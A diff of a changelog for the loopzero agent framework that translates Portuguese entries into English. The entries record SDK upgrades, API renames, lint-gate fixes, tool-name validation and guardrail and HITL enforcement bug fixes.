+- **BREAKING: two `loopzero-agents` re-exports are renamed, following `loopzero-sdk@4.39.0`.** `sessaoTemEscritor` becomes `sessionHasWriter` (in `loopzero-agents/persistence`) and `detectBwrapMemoizado` becomes `detectBwrapMemoized` (in `loopzero-agents/sandbox`). Both names were Portuguese and crossed the layer verbatim; the SDK translated them when it made its code English-only, and the layer keeps no alias, because an alias would keep the Portuguese identifier alive on the published surface, which is exactly what the change exists to remove. Anyone importing either one renames it at the call site; nothing else changes.
+- **`loopzero-sdk` goes from 4.27.0 to 4.39.0 and brings twelve fixes requested from here.** Among them: `run.stream()` no longer ends silently when the run fails (#101), extended thinking stops gluing one round's signature onto the next round's text (#122), `Agent.describe()` now reports the subagents the runtime actually resolves (#123), `mcpLifecycle: 'session'` finally keeps the MCP server alive between turns (#155) and the `azure-openai`, `cohere` and `gemini` embeddings now work (#128, #159). The compatibility gate (`SUPPORTED_SDK_RANGE`) already admitted the range, so no app needs to touch its config.
+- **BREAKING (behavior): SDK diagnostics are now silent by default (loopzero#147).** Without an installed sink, the library no longer writes anything to the terminal. Before, it went straight to stderr and corrupted the frame of any TUI. Anyone who read SDK warnings from stderr restores them with one line: `setDiagnosticsSink((m) => process.stderr.write(m))`.
 
 ### Fixed
 - **Guardrails now run on agents served over ACP (#139).** `toAgentFactory` compiled `.guardrails([...])` and dropped it, so an agent declaring "block prompt injection" answered injected prompts and one declaring "redact secrets" returned them when served rather than streamed. Input and output guards are enforced on the served handle, reusing the same functions the streaming runner uses. (The HITL half of that issue was already closed by M96.)
@@ -5768,56 +5768,56 @@ deve passar a ler `code`.
 - **The daily dogfood run stops failing (#152).** With no `OPENROUTER_API_KEY` the workflow now skips honestly instead of failing, so a missing key no longer produces a permanent red that trains everyone to ignore the dashboard. Its template matrix also targeted four templates removed by ADR-0023 — a second defect that had been hidden behind the first.
 
 ### Added
-- **Gate para marcador de tarefa esquecido, no lugar da regra que só sabia ver português (agent-builder#120).** `sonarjs/todo-tag` foi desligada porque casa "TODO" em qualquer caixa e "todo" é palavra comum do português — ela derrubou o build três vezes no M95 em prosa legítima, com **0 verdadeiros positivos contra 3 falsos**. O que ficou de resíduo: um marcador genuíno deixou de ser sinalizado, e o controle substituto virou **convenção**, que falha por omissão. `tests/lint/marcador-de-tarefa.test.ts` devolve o sinal casando só a forma que um marcador de verdade tem — MAIÚSCULA + dois-pontos, **dentro de comentário** — o que exclui tanto a prosa pt-BR quanto o marcador que o `loopzero generate` **emite** para o usuário. Contraprova por mutação, 2 de 2 vermelhas: marcador real plantado é achado; varredura vazia é reprovada pelo piso.
-- Roadmap amended: added **M66 — Unificar o transporte in-process em `loopzero-agents@4.x`** ao `ROADMAP-v2.md` (`/roadmap-feature transport-unification-4x`). Fecha o split 0.44.x↔4.x (dedup + causa-raiz provável do #77). Numeração global reconciliada (v1 chegou a M65 → next-free M66). A investigação da mutação espúria do `chat.ts` foi separada como **ad-hoc** (não milestone).
-- **`loopzero-agents/tools` — pass-through da superfície de `loopzero-sdk-tools` (M62).** O consumidor importa seus tools built-in prontos (`createReadFileTool`/`createShellTool`/… + `withName`/`withDescription`) da camada LoopZero em vez de `loopzero-sdk-tools` direto. Re-export puro, nunca enriquecido (parcimônia Rung 9 — o sugar é do próprio SDK-tools; envolver seria reinventar, blueprint Q5). Teste de superfície trava os 16 símbolos usados. `loopzero-sdk-tools` segue peer **opcional** (só quem usa o subpath precisa) e o range sobe para `>=0.20.0` (os factories mais novos vivem lá).
+- **A gate for forgotten task markers, replacing the rule that could only see Portuguese (agent-builder#120).** `sonarjs/todo-tag` was turned off because it matches "TODO" in any case and "todo" is a common Portuguese word: it broke the build three times in M95 on legitimate prose, with **0 true positives against 3 false ones**. The residue: a genuine marker was no longer flagged, and the replacement control became a **convention**, which fails by omission. `tests/lint/marcador-de-tarefa.test.ts` brings the signal back by matching only the shape a real marker has (UPPERCASE + colon, **inside a comment**), which excludes both pt-BR prose and the marker `loopzero generate` **emits** for the user. Mutation counter-proof, 2 of 2 red: a planted real marker is found; an empty sweep is failed by the floor.
+- Roadmap amended: added **M66: Unify the in-process transport in `loopzero-agents@4.x`** to `ROADMAP-v2.md` (`/roadmap-feature transport-unification-4x`). Closes the 0.44.x↔4.x split (dedup + likely root cause of #77). Global numbering reconciled (v1 reached M65 → next-free M66). The investigation of the spurious `chat.ts` mutation was split off as **ad-hoc** (not a milestone).
+- **`loopzero-agents/tools`: pass-through of the `loopzero-sdk-tools` surface (M62).** The consumer imports its ready-made built-in tools (`createReadFileTool`/`createShellTool`/… + `withName`/`withDescription`) from the LoopZero layer instead of `loopzero-sdk-tools` directly. Pure re-export, never enriched (Rung 9 parsimony: the sugar belongs to SDK-tools itself; wrapping it would be reinventing, blueprint Q5). A surface test locks the 16 symbols used. `loopzero-sdk-tools` stays an **optional** peer (only those who use the subpath need it) and the range rises to `>=0.20.0` (the newer factories live there).
 
 ### Fixed
-- **Template `default` do `create-loopzero` passa no próprio `npm run lint` (#93).** Um app recém-scaffoldado reprovava com `@typescript-eslint/no-empty-object-type` em `types/jobs.d.ts` — cuja `interface JobRegistry {}` é vazia de propósito, por ser a augmentação de módulo que o usuário preenche. A exceção é cirúrgica (`allowInterfaces: 'always'` apenas em `**/*.d.ts`): interface vazia é a forma canônica de declaration merging, e `type X = {}` continua sendo acusado, porque esse ainda é um erro de verdade
+- **The `create-loopzero` `default` template passes its own `npm run lint` (#93).** A freshly scaffolded app failed with `@typescript-eslint/no-empty-object-type` in `types/jobs.d.ts`, whose `interface JobRegistry {}` is empty on purpose, because it is the module augmentation the user fills in. The exception is surgical (`allowInterfaces: 'always'` only in `**/*.d.ts`): an empty interface is the canonical form of declaration merging, and `type X = {}` is still flagged, because that one is still a real error
 
 ### Fixed
-- **Dedup de tool-calls voltou a funcionar entre as duas fontes do stream (#138).** `mergeDeltaStream` registrava o `callId` do SDK (caminho `onDelta`) e consultava o `ToolUseBlock.id` do modelo (caminho `run.stream()`) — namespaces diferentes, então a mesma chamada nunca casava e renderizava **duas vezes**. O sink passa a registrar os dois ids que o SDK fornece para a mesma chamada. E o fallback `tc-${Date.now()}` para um `call_id` ausente saiu: um id novo a cada chamada nunca está no conjunto de dedup, então derrotava a dedup por construção — e ainda parecia um id de verdade
+- **Tool-call dedup works again across the two stream sources (#138).** `mergeDeltaStream` recorded the SDK's `callId` (the `onDelta` path) and looked up the model's `ToolUseBlock.id` (the `run.stream()` path), different namespaces, so the same call never matched and rendered **twice**. The sink now records both ids the SDK provides for the same call. And the `tc-${Date.now()}` fallback for a missing `call_id` is gone: a new id on every call is never in the dedup set, so it defeated dedup by construction, and it still looked like a real id
 
 ### Changed
-- **`serverDir` passa a valer também para o scan de WebSocket no `loopzero dev` (#95).** A correção de #95 alcançou o route-serving, o typed-client, as actions e o HMR, mas `vite-plugin/ws-upgrade.ts` continuava assumindo `<projectRoot>/server`. Num projeto com `serverDir: 'core'` as rotas HTTP eram encontradas e as de WebSocket não — pior que a falha original, porque fazia a opção parecer funcional. `setupWsUpgrade` passou a receber o `serverDir` já resolvido, e o import do scanner deixou de passar pelo barrel `internal-api.js` (que arrastava o grafo inteiro do servidor para dentro do plugin de dev)
-- **`ConfigurationError` unificado na classe do SDK (M61).** Havia **dois** `ConfigurationError` — o do `loopzero-agents` (`extends Error`) e o do `loopzero-sdk` (`extends LoopZeroAgentError`) — e um `catch (e instanceof ConfigurationError)` pegava um caminho de throw e **silenciosamente perdia o outro**. A camada agora **re-exporta a classe do SDK**, então throws de autoria (`loopzero-agents`) e de runtime (`loopzero-sdk`) são a **mesma** classe: `instanceof` vale através da fronteira nos dois sentidos. `new ConfigurationError('msg')` single-arg segue igual (opções do SDK são opcionais); continua `instanceof Error`. Re-export, não subclasse (subclasse seria `instanceof` assimétrico). Suíte 623 verde (zero-behavior). ADR `knowledge-base/adrs/0006-configuration-error-unification.md`.
+- **`serverDir` now also applies to the WebSocket scan in `loopzero dev` (#95).** The #95 fix reached route serving, the typed client, actions and HMR, but `vite-plugin/ws-upgrade.ts` still assumed `<projectRoot>/server`. In a project with `serverDir: 'core'` the HTTP routes were found and the WebSocket ones were not, which is worse than the original failure because it made the option look functional. `setupWsUpgrade` now receives the already-resolved `serverDir`, and the scanner import no longer goes through the `internal-api.js` barrel (which dragged the whole server graph into the dev plugin)
+- **`ConfigurationError` unified on the SDK class (M61).** There were **two** `ConfigurationError`s, the `loopzero-agents` one (`extends Error`) and the `loopzero-sdk` one (`extends LoopZeroAgentError`), and a `catch (e instanceof ConfigurationError)` caught one throw path and **silently missed the other**. The layer now **re-exports the SDK class**, so authoring throws (`loopzero-agents`) and runtime throws (`loopzero-sdk`) are the **same** class: `instanceof` holds across the boundary in both directions. Single-arg `new ConfigurationError('msg')` stays the same (SDK options are optional); it is still `instanceof Error`. Re-export, not a subclass (a subclass would make `instanceof` asymmetric). Suite of 623 green (zero-behavior). ADR `knowledge-base/adrs/0006-configuration-error-unification.md`.
 
 ### Added
-- **`GoalRunner` — o gêmeo OO do `runGoalLoop` livre do SDK (M59).** A fronteira em camadas continua: o SDK entrega orquestração de goal como free function (`runGoalLoop(agent, goal, options, deps)`); a camada LoopZero impõe a forma OO com uma classe `GoalRunner` paralela ao `AgentRunner`, para o consumidor autorar `new GoalRunner(agent).run(goal, options)` em vez da chamada livre. Diferente dos barris pass-through do M58, aqui **enriquece** uma primitiva de orquestração com um contrato — mas **delega, não reimplementa** (parcimônia Rung 9): `run` encaminha verbatim ao `runGoalLoop`, então o stream de `GoalEvent` e o `GoalResult` final são idênticos. Teste de paridade trava isso nos dois sentidos (tupla encaminhada exata + stream/result idênticos).
-- **Barris pass-through dos 5 domínios já-OO/puros do SDK (M58).** A fronteira em camadas `SDK → LoopZero → AgentBuilder`: o `loopzero-agents` passa a re-exportar os domínios do SDK que já são OO ou helpers puros, para o consumidor importar da camada LoopZero em vez de `loopzero-sdk*` direto. **Re-export, nunca wrapper** (parcimônia Rung 9 — envolver `Agent.create()` ou o puro `transcriptPath()` seria cerimônia). **core** no barril principal (`Agent`/`Squad`/`Tool`/`Provider` + tipos `SDKAgent`/`CustomTool`/`SessionRecord`); e 4 subpaths espelhando o SDK: `loopzero-agents/sandbox` (`LocalSandbox`/`SandboxBackend`/`SandboxConfig`), `/persistence` (`transcriptPath`/`encodeProjectDir`/`atomicWriteText`), `/interactive` (`InteractiveBackend`/`StartInteractive*`), `/pty` (`PtyInteractiveBackend`; peer opcional `loopzero-sdk-pty`). Um teste de superfície trava cada barril. O peer `loopzero-sdk` sobe para `^4.19.0` (os subpaths `/interactive` e `/sandbox` re-exportados vivem lá); o SDK do workspace foi atualizado 4.1.0 → 4.19.2 (mesmo major, minors retrocompatíveis — agents/loopzero/presenter verdes). Design em `knowledge-base/discoveries/blueprints/layered-oo-boundary-blueprint.md` (D2/Q3).
+- **`GoalRunner`: the OO twin of the SDK's free `runGoalLoop` (M59).** The layered boundary continues: the SDK delivers goal orchestration as a free function (`runGoalLoop(agent, goal, options, deps)`); the LoopZero layer imposes the OO shape with a `GoalRunner` class parallel to `AgentRunner`, so the consumer writes `new GoalRunner(agent).run(goal, options)` instead of the free call. Unlike the M58 pass-through barrels, this one **enriches** an orchestration primitive with a contract, but it **delegates, it does not reimplement** (Rung 9 parsimony): `run` forwards verbatim to `runGoalLoop`, so the `GoalEvent` stream and the final `GoalResult` are identical. A parity test locks this in both directions (exact forwarded tuple + identical stream/result).
+- **Pass-through barrels for the SDK's 5 already-OO/pure domains (M58).** The layered boundary `SDK → LoopZero → AgentBuilder`: `loopzero-agents` now re-exports the SDK domains that are already OO or pure helpers, so the consumer imports from the LoopZero layer instead of `loopzero-sdk*` directly. **Re-export, never a wrapper** (Rung 9 parsimony: wrapping `Agent.create()` or the pure `transcriptPath()` would be ceremony). **core** in the main barrel (`Agent`/`Squad`/`Tool`/`Provider` + types `SDKAgent`/`CustomTool`/`SessionRecord`); and 4 subpaths mirroring the SDK: `loopzero-agents/sandbox` (`LocalSandbox`/`SandboxBackend`/`SandboxConfig`), `/persistence` (`transcriptPath`/`encodeProjectDir`/`atomicWriteText`), `/interactive` (`InteractiveBackend`/`StartInteractive*`), `/pty` (`PtyInteractiveBackend`; optional peer `loopzero-sdk-pty`). A surface test locks each barrel. The `loopzero-sdk` peer rises to `^4.19.0` (the re-exported `/interactive` and `/sandbox` subpaths live there); the workspace SDK was updated 4.1.0 → 4.19.2 (same major, backward-compatible minors; agents/loopzero/presenter green). Design in `knowledge-base/discoveries/blueprints/layered-oo-boundary-blueprint.md` (D2/Q3).
 
 ### Changed
-- **Superfície de autoria do `loopzero-agents` agora é 100% OO (M57).** As ~14 factory functions livres de capability (`memory`, `skills`, `contextWindow`, `checkpoint`, `subAgents`, `projectContext`, `mcpServers`, `guardrails`, `humanInTheLoop`, `skillsOptions`, `settingSources`, `plugins`, `runContext`, `skillsResolver`) viraram **classes**, e os dois builders livres viraram fábricas estáticas — terminando a migração `X.create()` que o `loopzero-sdk` já concluiu na v3.0. As 9 de atribuição pura compartilham uma base `FieldCapability` (uma linha cada, DRY sem cerimônia); as 5 que carregam comportamento (validação/delegação/merge/warning) mantêm o corpo exato, só relocado. **BREAKING (API):** `memory(x)` → `new MemoryCapability(x)`, `skills(x)` → `new SkillsCapability(x)`, `agent()` → `AgentBuilder.create()`, `contextualTool(x)` → `ContextualTool.of(x)` (e análogos) — mecânico, 1:1, sem mudança de comportamento. Reverte o ADR-0001 § 4 (`skills()` como factory era o contra-exemplo documentado): a premissa "uma classe sem estado é cerimônia" valia quando `skills` era o único caso puro; com 16/16 classes o idioma único é o modelo mental, e a exceção é que vira cerimônia. Prova zero-behavior: a suíte determinística (608) + a de tipos (104) passam **sem editar uma expectativa** após repontar os call-sites. Decisões em `knowledge-base/adrs/0005-sugar-to-oo.md`.
+- **The `loopzero-agents` authoring surface is now 100% OO (M57).** The ~14 free capability factory functions (`memory`, `skills`, `contextWindow`, `checkpoint`, `subAgents`, `projectContext`, `mcpServers`, `guardrails`, `humanInTheLoop`, `skillsOptions`, `settingSources`, `plugins`, `runContext`, `skillsResolver`) became **classes**, and the two free builders became static factories, finishing the `X.create()` migration that `loopzero-sdk` already completed in v3.0. The 9 pure-assignment ones share a `FieldCapability` base (one line each, DRY without ceremony); the 5 that carry behavior (validation/delegation/merge/warning) keep their exact body, only relocated. **BREAKING (API):** `memory(x)` → `new MemoryCapability(x)`, `skills(x)` → `new SkillsCapability(x)`, `agent()` → `AgentBuilder.create()`, `contextualTool(x)` → `ContextualTool.of(x)` (and similar): mechanical, 1:1, no behavior change. Reverts ADR-0001 § 4 (`skills()` as a factory was the documented counter-example): the premise "a stateless class is ceremony" held when `skills` was the only pure case; with 16/16 classes the single idiom is the mental model, and the exception is what becomes ceremony. Zero-behavior proof: the deterministic suite (608) + the type suite (104) pass **without editing a single expectation** after repointing the call sites. Decisions in `knowledge-base/adrs/0005-sugar-to-oo.md`.
 
 ### Added
-- **ROADMAP-v2 aberto — camada OO `SDK → LoopZero → AgentBuilder` (M57–M63).** A segunda geração (v1 está 57/57) elimina as ~12 factory functions livres do `loopzero-agents` (sugar → classes, terminando a migração `X.create()` que o SDK já fez) e corta o import direto de `loopzero-sdk*` no agent-builder (20 arquivos, 8 domínios), com re-export enriquecido **seletivo** (pass-through onde é já-OO/puro, interface/classe onde há orquestração/estado). Design em `knowledge-base/discoveries/blueprints/layered-oo-boundary-blueprint.md` (SHIPPABLE 100). O M57 reverte o ADR-0001 (skills-como-função) com fundamento registrado.
+- **ROADMAP-v2 opened: OO layer `SDK → LoopZero → AgentBuilder` (M57-M63).** The second generation (v1 is at 57/57) removes the ~12 free factory functions from `loopzero-agents` (sugar → classes, finishing the `X.create()` migration the SDK already did) and cuts the direct `loopzero-sdk*` import in agent-builder (20 files, 8 domains), with **selective** enriched re-export (pass-through where it is already OO/pure, interface/class where there is orchestration/state). Design in `knowledge-base/discoveries/blueprints/layered-oo-boundary-blueprint.md` (SHIPPABLE 100). M57 reverts ADR-0001 (skills-as-function) with recorded reasoning.
 
 ### Added
-- **`AgentRunnerBuilder.loopStrategy(custom)` — critério de parada injetável (M54).** O quarto eixo de OCP do runner (os outros três — reflexão, compactação, produção do round — já eram injetáveis) abre por composição (Strategy). A custom vence sobre a estratégia derivada do spec, como `.compaction()`. **O teto de terminação passa a ser garantia do runner, não convenção de cada estratégia:** antes as 3 built-in embutiam `round < maxIterations` no próprio `shouldContinue`, então uma custom `() => true` rodaria para sempre; agora o runner limita qualquer estratégia em `maxIterations` (`finishReason: 'step_limit'`). Breaking de tipo: `LoopStrategy.name` relaxado para `string` (o `z.enum` interno valida os 3 nomes built-in em runtime). Prior art: `opencode` aplica o teto no runner (`step >= maxSteps`). Decisões em `knowledge-base/adrs/0004-loop-strategy-seam.md`.
+- **`AgentRunnerBuilder.loopStrategy(custom)`: injectable stop criterion (M54).** The runner's fourth OCP axis (the other three, reflection, compaction and round production, were already injectable) opens by composition (Strategy). The custom one wins over the strategy derived from the spec, like `.compaction()`. **The termination ceiling is now guaranteed by the runner, not a convention of each strategy:** before, the 3 built-ins embedded `round < maxIterations` in their own `shouldContinue`, so a custom `() => true` would run forever; now the runner caps any strategy at `maxIterations` (`finishReason: 'step_limit'`). Type-level breaking change: `LoopStrategy.name` relaxed to `string` (the internal `z.enum` validates the 3 built-in names at runtime). Prior art: `opencode` applies the ceiling in the runner (`step >= maxSteps`). Decisions in `knowledge-base/adrs/0004-loop-strategy-seam.md`.
 
 ### Removed
-- **Remoção de concessões de retrocompatibilidade do M55 (M56).** `ToolboxCapability.compile()` — método público com zero chamadores, mantido no M55 só porque remover API pública quebra consumidor — foi **deletado** (`apply()` é o único caminho). O reexport **interno duplicado** de `ConfigurationError` por `capability/capabilities.ts` saiu — a classe segue exportada pelo **barril público** (`import { ConfigurationError } from 'loopzero-agents'` continua funcionando; um teste `public-api-surface` trava isso). Só um deep-import do caminho interno `capability/capabilities.js` é afetado. 8 devDependencies não usadas removidas (`@types/pg`, `autocannon`, `pg`, `unplugin-swc`, `wrangler` na raiz; `@types/pg`, `pg`, `pg-mem` em `packages/loopzero`). Decisões em `knowledge-base/adrs/0003-no-backcompat-concessions.md`.
+- **Removal of the M55 backward-compatibility concessions (M56).** `ToolboxCapability.compile()`, a public method with zero callers kept in M55 only because removing public API breaks consumers, was **deleted** (`apply()` is the only path). The **duplicated internal** reexport of `ConfigurationError` through `capability/capabilities.ts` is gone; the class is still exported by the **public barrel** (`import { ConfigurationError } from 'loopzero-agents'` still works; a `public-api-surface` test locks this). Only a deep import of the internal path `capability/capabilities.js` is affected. 8 unused devDependencies removed (`@types/pg`, `autocannon`, `pg`, `unplugin-swc`, `wrangler` at the root; `@types/pg`, `pg`, `pg-mem` in `packages/loopzero`). Decisions in `knowledge-base/adrs/0003-no-backcompat-concessions.md`.
 
 ### Changed
-- **Gate de código morto agora vale para o monorepo inteiro (M56).** `knip.json` passa a ter `exports` e `types` em `error` (era `off`), e o override `knip-exports.json` que o M55 usava só para `packages/agents` foi deletado. A limpeza que isso exigiu removeu **195 símbolos exportados sem consumidor em 110 arquivos**; 10 ficaram provadamente mortos após perder o `export` e foram deletados. Os dois `throw new Error` genéricos em `compileTools` viraram `ConfigurationError` tipados. O gate `check:direction` foi corrigido para enforçar aciclicidade real (lê o conjunto que o principal consome) em vez de proibir toda dependência de volta — `loopzero-tauri`, um adapter ACIMA do principal, deixa de ser falso-positivo. Provado nos dois sentidos: verde agora, vermelho sob mutação.
+- **The dead-code gate now applies to the whole monorepo (M56).** `knip.json` now has `exports` and `types` at `error` (it was `off`), and the `knip-exports.json` override M55 used only for `packages/agents` was deleted. The cleanup this required removed **195 exported symbols with no consumer across 110 files**; 10 were provably dead after losing their `export` and were deleted. The two generic `throw new Error` in `compileTools` became typed `ConfigurationError`s. The `check:direction` gate was fixed to enforce real acyclicity (it reads the set the main package consumes) instead of forbidding every dependency back; `loopzero-tauri`, an adapter ABOVE the main package, is no longer a false positive. Proven in both directions: green now, red under mutation.
 
 ### Fixed
-- **23 dos 24 achados de lint que estavam invisíveis (agent-builder#319).** Com o gate voltando a terminar, apareceu a dívida que ninguém conseguia ver. Cada substituição de API depreciada foi **medida antes**, não presumida a partir da mensagem: `.finite()` do zod é literalmente no-op em 4.4.3 (mesmo veredito para `Infinity`/`-Infinity`/`NaN`/`1.5`/`0`, com e sem), e `z.email()`/`z.uuid()` produzem JSON Schema **byte-idêntico** ao de `z.string().email()`/`.uuid()` com a mesma rejeição — o que importa porque um deles alimenta o fixture de emissão de OpenAPI. `error.format()` virou `z.treeifyError`, com a asserção conferida nas duas formas. O ternário aninhado do serializador OTLP virou `switch` (a lista de tipos do OTLP é aberta: `arrayValue`/`doubleValue`/`kvlistValue` viram `case`, não mais um nível). `AgentsTab` (144 linhas) cedeu a seção de stream ao vivo — costura escolhida por ser o único bloco com estado e ação próprios, não pelo teto do lint. Props de React ganharam `Readonly<>` no parâmetro. Três falsos positivos ficaram com escape honesto e racional no sítio: o Null Object de `NoopSpan`, o `Set.add` repetido que É o teste de deduplicação, e um regex acusado de ReDoS que resolve entrada adversarial de 50 000 caracteres em 1 ms — medido, não argumentado. `.bench.ts` entrou na relaxação de teste (era o único arquivo de teste sob regra de produção); `tests/**` NÃO virou `**/tests/**`, porque alargar esconderia achados que hoje passam.
-- **`npm run lint` volta a terminar, e a camada volta a ter veredito de lint (agent-builder#119).** `eslint . --max-warnings=0` não terminava: OOM com heap padrão, OOM com 8 GB, e com 12 GB parava de estourar mas não convergia — morto em 15 min com RSS de ~10,5 GB. O gate ficou **sem veredito por duas rodadas de revisão**, e três erros de lint reais chegaram a `develop` porque só execução escopada respondia. Medido por grupo, cada um termina sozinho (12 s/0,85 GB a 206 s/2,9 GB) e a **soma dos picos** dá ~9,6 GB, que é o RSS observado: a causa é `projectService: true` sobre o monorepo **num processo só**, mantendo o programa TypeScript de cada pacote vivo ao mesmo tempo. `npm run lint` agora roda **um processo por grupo** (`scripts/lint-por-grupo.mjs`), então o teto passa a ser o maior grupo e não a soma. Medido depois: **867 s, pico 2,9 GB, exit code de verdade**. Os grupos são derivados do índice do git cruzado com o `isPathIgnored` do próprio ESLint — lista à mão falharia por omissão, deixando um pacote novo fora da varredura sem ninguém notar — e o script recusa rodar se a cobertura não fechar.
-- **A zona de estudo saiu do lint (agent-builder#119).** `.claude/knowledge-base/references/**` são clones de projetos de terceiros, lidos para aprender e nunca editados. `next.js` sozinho custava **264 s dos 867 s** — 30% do tempo do gate gasto em código que não é nosso e que ninguém pode consertar aqui.
-- **`sonarjs/todo-tag` não alcançava `.js`, e o próprio `eslint.config.js` reprovava (agent-builder#120).** O desligamento morava no bloco `files: ['**/*.{ts,tsx,mts,cts}']`, então o arquivo de configuração — que é `.js` — continuava sob a regra, e reprovava **três vezes** no comentário que explicava o desligamento. Ninguém tinha visto porque o lint não terminava (#119); este foi o primeiro achado do lint por grupo. O bloco agora vale para toda extensão, que é o que a decisão sempre quis dizer.
-- **Nome de tool: a regra do SDK era replicada pela metade, e o defeito continuava vivo (M55).** O fix do #145 corrigiu o separador mas copiou **uma** das **três** regras que o `loopzero-sdk` impõe a um nome de tool. Consequência mensurável: um toolbox com `namespace: 'mcp'` mintava `mcp_deploy`, passava na validação de autoria e era **rejeitado pelo `Agent.create`** (`tool_reserved_name`) — a mesma classe do #145, por outro eixo. Agora a validação vive **dentro** do único produtor do nome (`toolRuntimeName`), então nenhum caminho escapa dela — incluindo `compileTools`, que é exportado publicamente. **BREAKING (comportamento):** `compileTools` passa a lançar `ConfigurationError` na compilação para um par namespace/tool que antes só era rejeitado depois, pelo `Agent.create`; a mensagem nomeia o nome ofensor e distingue "composição estourou 64 caracteres" de "caractere inválido". Decisões e gatilhos de revisão em `knowledge-base/adrs/0002-tool-name-single-source.md`.
+- **23 of the 24 lint findings that were invisible (agent-builder#319).** With the gate finishing again, the debt nobody could see showed up. Each deprecated API replacement was **measured first**, not assumed from the message: zod's `.finite()` is literally a no-op in 4.4.3 (same verdict for `Infinity`/`-Infinity`/`NaN`/`1.5`/`0`, with and without it), and `z.email()`/`z.uuid()` produce JSON Schema **byte-identical** to `z.string().email()`/`.uuid()` with the same rejection, which matters because one of them feeds the OpenAPI emission fixture. `error.format()` became `z.treeifyError`, with the assertion checked in both forms. The OTLP serializer's nested ternary became a `switch` (OTLP's type list is open: `arrayValue`/`doubleValue`/`kvlistValue` become a `case`, not another level). `AgentsTab` (144 lines) gave up its live-stream section, a seam chosen because it is the only block with its own state and action, not because of the lint ceiling. React props got `Readonly<>` on the parameter. Three false positives kept an honest, reasoned escape at the site: the `NoopSpan` Null Object, the repeated `Set.add` that IS the deduplication test, and a regex flagged for ReDoS that resolves a 50 000-character adversarial input in 1 ms (measured, not argued). `.bench.ts` joined the test relaxation (it was the only test file under a production rule); `tests/**` did NOT become `**/tests/**`, because widening would hide findings that pass today.
+- **`npm run lint` finishes again, and the layer has a lint verdict again (agent-builder#119).** `eslint . --max-warnings=0` did not finish: OOM with the default heap, OOM with 8 GB, and with 12 GB it stopped blowing up but did not converge, killed at 15 min with an RSS of ~10,5 GB. The gate went **without a verdict for two review rounds**, and three real lint errors reached `develop` because only scoped runs answered. Measured per group, each one finishes on its own (12 s/0,85 GB to 206 s/2,9 GB) and the **sum of the peaks** comes to ~9,6 GB, which is the observed RSS: the cause is `projectService: true` over the monorepo **in a single process**, keeping every package's TypeScript program alive at the same time. `npm run lint` now runs **one process per group** (`scripts/lint-por-grupo.mjs`), so the ceiling becomes the largest group, not the sum. Measured afterwards: **867 s, 2,9 GB peak, a real exit code**. The groups are derived from the git index crossed with ESLint's own `isPathIgnored` (a hand-written list would fail by omission, leaving a new package out of the sweep without anyone noticing) and the script refuses to run if coverage does not close.
+- **The study zone left the lint (agent-builder#119).** `.claude/knowledge-base/references/**` are clones of third-party projects, read to learn and never edited. `next.js` alone cost **264 s of the 867 s**, 30% of the gate's time spent on code that is not ours and that nobody can fix here.
+- **`sonarjs/todo-tag` did not reach `.js`, and `eslint.config.js` itself failed (agent-builder#120).** The opt-out lived in the `files: ['**/*.{ts,tsx,mts,cts}']` block, so the config file (which is `.js`) stayed under the rule, and failed **three times** on the comment that explained the opt-out. Nobody had seen it because the lint did not finish (#119); this was the first finding of the per-group lint. The block now applies to every extension, which is what the decision always meant.
+- **Tool name: the SDK rule was replicated halfway, and the defect was still alive (M55).** The #145 fix corrected the separator but copied **one** of the **three** rules `loopzero-sdk` imposes on a tool name. Measurable consequence: a toolbox with `namespace: 'mcp'` minted `mcp_deploy`, passed authoring validation and was **rejected by `Agent.create`** (`tool_reserved_name`), the same class as #145 along another axis. Now the validation lives **inside** the only producer of the name (`toolRuntimeName`), so no path escapes it, including `compileTools`, which is publicly exported. **BREAKING (behavior):** `compileTools` now throws `ConfigurationError` at compile time for a namespace/tool pair that was previously rejected only later, by `Agent.create`; the message names the offending name and distinguishes "composition exceeded 64 characters" from "invalid character". Decisions and review triggers in `knowledge-base/adrs/0002-tool-name-single-source.md`.
 
 ### Changed
-- **O gate HITL e a tool passam a ser derivados de UMA estrutura (M55).** `ToolboxCapability` montava o walk para compilar as tools e percorria as declarações **de novo** para montar as chaves do gate — duas derivações da mesma identidade, que foi exatamente como as duas divergiram no #145 (a tool virou `ns_tool`, o gate ficou `ns.tool`, e o HITL foi silenciosamente desgatilhado). Agora uma derivação alimenta os dois compiladores, então elas não podem discordar por construção. Sem mudança observável de saída.
+- **The HITL gate and the tool are now derived from ONE structure (M55).** `ToolboxCapability` built the walk to compile the tools and went through the declarations **again** to build the gate keys: two derivations of the same identity, which is exactly how the two diverged in #145 (the tool became `ns_tool`, the gate stayed `ns.tool`, and HITL was silently ungated). Now one derivation feeds both compilers, so they cannot disagree by construction. No observable output change.
 
 ### Fixed
-- **Toolbox com `namespace` gerava um nome de tool que o SDK REJEITA (#145).** `toolRuntimeName` unia namespace e tool com `.`, fora do charset aceito pelo `loopzero-sdk` (`/^[a-zA-Z][a-zA-Z0-9_-]{0,63}$/`) — ou seja, um caminho **documentado** nunca funcionou contra um provider real. O separador passa a ser `_` (`ops_deploy`), o nome é validado na **autoria** (um namespace impossível falha ali, não quando o modelo chama a tool), e a `ToolboxCapability` deixa de duplicar a construção da chave HITL — a duplicação era o que deixava o gate divergir da tool. Teste de regressão exercita a validação **real** do `Agent.create`, sem mock: era o mock universal do SDK nas suítes que escondia o defeito desde M4.
+- **A toolbox with `namespace` produced a tool name the SDK REJECTS (#145).** `toolRuntimeName` joined namespace and tool with `.`, outside the charset `loopzero-sdk` accepts (`/^[a-zA-Z][a-zA-Z0-9_-]{0,63}$/`), so a **documented** path never worked against a real provider. The separator is now `_` (`ops_deploy`), the name is validated at **authoring** time (an impossible namespace fails there, not when the model calls the tool), and `ToolboxCapability` no longer duplicates building the HITL key; the duplication was what let the gate diverge from the tool. A regression test exercises the **real** `Agent.create` validation, without mocks: the universal SDK mock in the suites was what hid the defect since M4.
 
 ### Added
-- Roadmap amended: added M56 — remover TODA concessão de retrocompatibilidade do M55 (`/roadmap-feature no-backcompat-concessions`). Duas das seis concessões são a **mesma patologia que o M55 existiu para corrigir**, deixada de pé por compatibilidade: `ToolboxCapability.compile()` é método público com zero chamadores, e o gate de exports foi ligado só para `packages/agents`, deixando os outros cinco workspaces com a política cega que fez "knip limpo" passar com órfão presente. Medido: 109 arquivos / 25 exports / 170 types órfãos no monorepo.
